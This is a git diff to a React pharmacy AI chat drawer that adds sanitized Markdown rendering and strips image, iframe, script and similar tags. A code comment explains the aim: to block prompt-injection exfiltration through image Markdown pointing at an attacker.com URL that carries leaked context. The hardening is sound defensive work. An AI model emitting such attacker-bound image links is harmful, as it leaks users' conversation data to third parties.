@@ -3,6 +3,18 @@
 import { useEffect, useRef, useState } from 'react'
 import { useAiChat } from '@/context/AiChatContext'
 import { X, Send, ShieldAlert, Stethoscope, Sparkles } from 'lucide-react'
+import ReactMarkdown from 'react-markdown'
+import remarkGfm from 'remark-gfm'
+import rehypeSanitize, { defaultSchema } from 'rehype-sanitize'
+
+// 07 §3.1：安全 Markdown schema（在 defaultSchema 基础上彻底移除 img/iframe/script/style/form，
+// 防止通过图片 Markdown ![](https://attacker.com/?leak=...) 窃取上下文 / Prompt Injection）
+const safeSchema = {
+  ...defaultSchema,
+  tagNames: (defaultSchema.tagNames || []).filter(
+    (t) => !['img', 'iframe', 'script', 'style', 'form', 'object', 'embed', 'svg', 'math'].includes(t),
+  ),
+}
 
 // ════════════════════════════════════════════════════════════════
 // LC-ONE V4.0 全局 AI 药学协作抽屉（src/components/pharmacy/GlobalAiDrawer.tsx）
@@ -249,7 +261,13 @@ export default function GlobalAiDrawer() {
                     </div>
                   </div>
                 )}
-                {msg.content && <p>{msg.content}</p>}
+                {msg.content && (
+                  <div className="prose prose-sm max-w-none ai-markdown">
+                    <ReactMarkdown remarkPlugins={[remarkGfm]} rehypePlugins={[[rehypeSanitize, safeSchema]]}>
+                      {msg.content}
+                    </ReactMarkdown>
+                  </div>
+                )}
                 {msg.streaming && msg.content && <span className="inline-block w-1.5 h-4 bg-gray-400 animate-pulse align-middle ml-0.5" />}
 
                 {/* DDI 转药剂师提示 */}
